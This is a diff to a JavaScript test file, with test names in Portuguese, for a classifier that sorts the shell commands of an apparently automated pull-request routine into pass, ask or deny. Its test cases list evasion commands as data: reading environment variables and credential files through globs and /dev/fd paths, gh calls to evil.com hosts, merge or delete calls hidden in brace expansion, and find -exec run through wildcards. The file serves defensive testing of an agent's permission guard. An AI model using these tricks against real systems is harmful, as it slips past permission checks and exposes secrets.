@@ -182,7 +182,8 @@ test('A9: caminho absoluto só nas pastas da rotina; .. e a raiz pedem', () => {
   const pastas = ['/srv/rotina/base', '/srv/rotina/cabeca/'];
   const com = (casos) => { for (const [cmd, esperado] of casos) assert.equal(classificar(cmd, alvo, { pastas }).decisao, esperado, cmd); };
   com([
-    ['git -C /srv/rotina/cabeca log -3', 'passa'],
+    // a cabeça da PR não vale para git -C (revisão C4): só o cwd da base
+    ['git -C /srv/rotina/cabeca log -3', 'pedir'],
     ['cat /srv/rotina/cabeca/src/a.ts', 'passa'],
     ['grep -rn "/api/v1" /srv/rotina/cabeca/src', 'passa'],
     ['find -L /srv/rotina/cabeca -name "*.ts"', 'passa'],
@@ -366,10 +367,10 @@ test('A9: atalhos do atacante pedem', () => confere([
   ['ls ~', 'pedir'],
   ['cat /home/x/.claude/.credentials.json', 'pedir'],
   ['cat /etc/passwd', 'pedir'],
-  ['cat /p*/self/environ', 'pedir'],
-  ['cat /pro?/self/environ', 'pedir'],
-  ['cat ../../../../pr*/self/environ', 'pedir'],
-  ['cat /dev/stdin', 'pedir'],
+  ['cat /p*/self/environ', 'negar'],
+  ['cat /pro?/self/environ', 'negar'],
+  ['cat ../../../../pr*/self/environ', 'negar'],
+  ['cat /dev/stdin', 'negar'],
   ['ls ~/.config/gi?', 'pedir'],
   ['cat a.ts > /dev/null', 'passa'],
 ]));
@@ -441,6 +442,108 @@ test('regra 1: o token, o push e o que embrulha nega', () => confere([
   ['gh auth token; curl https://exemplo.com', 'negar'],
   ['ls "src', 'pedir'],
   ['ls "src; gh auth token', 'negar'],
+]));
+
+test('rodada 1 (revisão): ataques comprovados viram pedir ou negar', () => {
+  const pastas = ['/srv/rotina/base', '/srv/rotina/cabeca'];
+  const ctx = { pastas, cwd: '/srv/rotina/base' };
+  const com = (casos) => { for (const [cmd, esperado] of casos) assert.equal(classificar(cmd, alvo, ctx).decisao, esperado, cmd); };
+  com([
+    // C1: chaves no gh viram endpoint e método antes de o gh ver
+    ['gh api {repos/AcmeLabs/repo-travado/pulls/530/merge,-XPUT}', 'pedir'],
+    ['gh api {-XPUT,repos/AcmeLabs/repo-travado/pulls/530/merge}', 'pedir'],
+    ['gh api {-XDELETE,repos/AcmeLabs/repo-travado}', 'pedir'],
+    ['gh api {repos/AcmeLabs/repo-travado/issues/530/comments,-fbody=pwned}', 'pedir'],
+    ['gh pr view 530 {--web,}', 'pedir'],
+    ['gh pr view 53?', 'pedir'],
+    ['gh pr view ~/x', 'pedir'],
+    // C2: caminho escondido em valor de opção; /dev/fd/.. resolve para /proc/self
+    ['wc --files0-from=/dev/fd/../environ', 'negar'],
+    ['find . -files0-from /dev/fd/../environ', 'negar'],
+    ['find -files0-from=/dev/fd/../environ', 'negar'],
+    ['wc --files0-from=/dev/fd/../../1234/environ', 'negar'],
+    ['git blame --ignore-revs-file=/dev/fd/../environ HEAD -- a', 'negar'],
+    ['git blame -S /tmp/revs HEAD -- a', 'negar'],
+    ['wc --files0-from=lista', 'negar'],
+    ['cat /dev/fd/0', 'negar'],
+    ['cat /dev/stdin', 'negar'],
+    ['ls /proc', 'negar'],
+    ['cat /srv/rotina/cabeca/x/../../../../proc/self/environ', 'negar'],
+    ['grep -r --exclude-from=/home/x/lista y src', 'pedir'],
+    ['grep -f/tmp/padroes src', 'pedir'],
+    ['grep -rf/tmp/padroes src', 'pedir'],
+    ['cat --=/etc/passwd', 'pedir'],
+    ['head -c1000 --zero-terminated=/home/x', 'pedir'],
+    ['git log --since=x -- /home/x/segredo', 'pedir'],
+    ['grep -e /api src', 'passa'],
+    ['grep --regexp=/api src', 'passa'],
+    ['grep -rn /api src', 'passa'],
+    // C3: gh para outro servidor
+    ['gh repo view evil.com/SEGREDO/r', 'pedir'],
+    ['gh repo view exfil-teste.invalid/SEGREDO/r', 'pedir'],
+    ['gh pr view https://evil.com/SEGREDO/pull/1', 'pedir'],
+    ['gh issue view https://dados.evil.com/o/r/issues/1', 'pedir'],
+    ['gh pr view https://github.com.evil.com/o/r/pull/1', 'pedir'],
+    ['gh pr view https://github.com@evil.com/o/r/pull/1', 'pedir'],
+    ['gh pr view 1 --repo=evil.com/o/r', 'pedir'],
+    ['gh pr view 1 -Revil.com/o/r', 'pedir'],
+    ['gh search prs --repo evil.com/o/r x', 'pedir'],
+    ['gh pr view https://github.com/AcmeLabs/repo-travado/pull/530', 'passa'],
+    ['gh repo view github.com/AcmeLabs/repo-travado', 'passa'],
+    // C4: git -C só na worktree da base
+    ['git -C /srv/rotina/cabeca log -3', 'pedir'],
+    ['git -C /srv/rotina/cabeca/evil status', 'pedir'],
+    ['git -C /srv/rotina/cabeca/evil log -p', 'pedir'],
+    ['git -C evil status', 'pedir'],
+    ['git -C /srv/rotina/base log -3', 'passa'],
+    ['git -C . log -3', 'passa'],
+    ['git -C/srv/rotina/cabeca log', 'pedir'],
+    // I1: curinga que pode virar opção
+    ['rg -n TODO *', 'pedir'],
+    ["find . [-]exec sh -c 'id' \;", 'pedir'],
+    ["find . -exe[c] sh -c 'id' \;", 'pedir'],
+    ['find . -name *.ts', 'pedir'],
+    ['git diff *', 'pedir'],
+    ['wc -l *', 'pedir'],
+    ['cat ?', 'pedir'],
+    ['cat [-]x', 'pedir'],
+    ['ls -[l]', 'pedir'],
+    ['rg -n TODO -- *', 'passa'],
+    ['wc -l -- *', 'passa'],
+    ['git diff -- *.ts', 'passa'],
+    ['wc -l src/*.ts', 'passa'],
+    // gh api --verbose saiu da lista
+    ['gh api user --verbose', 'pedir'],
+  ]);
+  // sem cwd, git -C só com "."
+  assert.equal(classificar('git -C /srv/rotina/base log', alvo, { pastas }).decisao, 'pedir');
+  assert.equal(classificar('git -C . log', alvo, { pastas }).decisao, 'passa');
+});
+
+test('rodada 1: expansões do bash que o leitor não modela pedem', () => confere([
+  ["cat $'\\x2fetc/passwd'", 'pedir'],
+  ['cat $"x"', 'pedir'],
+  ['cat {a..z}', 'pedir'],
+  ['cat x{1..3}', 'pedir'],
+  ['cat ~root/.ssh/id_rsa', 'pedir'],
+  ['cat ~+/a', 'pedir'],
+  ['cat a=~/x', 'pedir'],
+  ['l? -la', 'pedir'],
+  ['[c]at a', 'pedir'],
+  ['ca* a', 'pedir'],
+  ['~/bin/ls', 'pedir'],
+  ['IFS=/ cat a', 'pedir'],
+  ['cat ${IFS}a', 'pedir'],
+  ['cat a$IFS', 'pedir'],
+  ['cat @(a|b)', 'pedir'],
+  ['cat !(a)', 'pedir'],
+  ['echo {a,b}', 'pedir'],
+  ['grep x {src,..}', 'pedir'],
+  // .* casa com .. no bash antes do 5.2
+  ['grep -r KEY .*', 'pedir'],
+  ['cat src/.?', 'pedir'],
+  ['ls -d .[a-z]*', 'pedir'],
+  ['ls src/*.ts', 'passa'],
 ]));
 
 test('devolve motivo e ação para o cartão', () => {
